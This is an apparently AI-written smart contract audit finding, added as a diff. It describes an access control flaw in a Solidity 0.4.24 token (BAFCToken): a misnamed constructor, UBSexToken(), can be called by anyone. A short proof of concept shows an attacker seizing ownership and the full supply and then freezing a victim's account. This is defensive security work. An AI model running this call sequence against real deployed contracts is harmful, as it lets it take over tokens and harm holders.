@@ -1,0 +1,47 @@
+### Access Control Finding
+
+1. **Function: `UBSexToken()`**  
+   **Location:**  
+   - `BAFCToken.sol` (around **line 162-166**)  
+   - `MainContractFlattened.sol` (around **line 168-172**)  
+
+   **Issue:**  
+   This function is intended to be the constructor, but its name does **not** match the contract name (`BAFCToken`) and it does not use the `constructor` keyword (required style in 0.4.24).  
+   As a result, `UBSexToken()` is a normal **public callable function** with no access control.
+
+   **Why this is an access control vulnerability:**  
+   Any external account can call `UBSexToken()` and perform privileged initialization logic:
+   - set `owner = msg.sender` (take ownership),
+   - set `totalSupply`,
+   - assign full supply to themselves (`balances[owner] = totalSupply`).
+
+   This allows unauthorized ownership takeover and arbitrary re-initialization of critical state.
+
+---
+
+### Proof of Concept (PoC)
+
+```solidity
+// Assume token is already deployed as `token`
+address attacker = 0x...;
+
+// 1) Before call, owner is likely zero or previous caller
+token.owner(); // e.g., 0x0000000000000000000000000000000000000000
+
+// 2) Attacker calls the misnamed constructor
+token.UBSexToken({from: attacker});
+
+// 3) Attacker becomes owner and receives full supply
+assert(token.owner() == attacker);
+assert(token.balanceOf(attacker) == 1.9 * 10**26);
+
+// 4) Attacker can now use onlyOwner functions
+token.freezeAccount(victim, true, {from: attacker});
+token.switchLiquidity(false, {from: attacker});
+```
+
+Also, another attacker can call `UBSexToken()` again later to re-take ownership.
+
+---
+
+If you want, I can also provide a patched version (using `constructor()` and one-time initialization guard) compatible with Solidity 0.4.24.
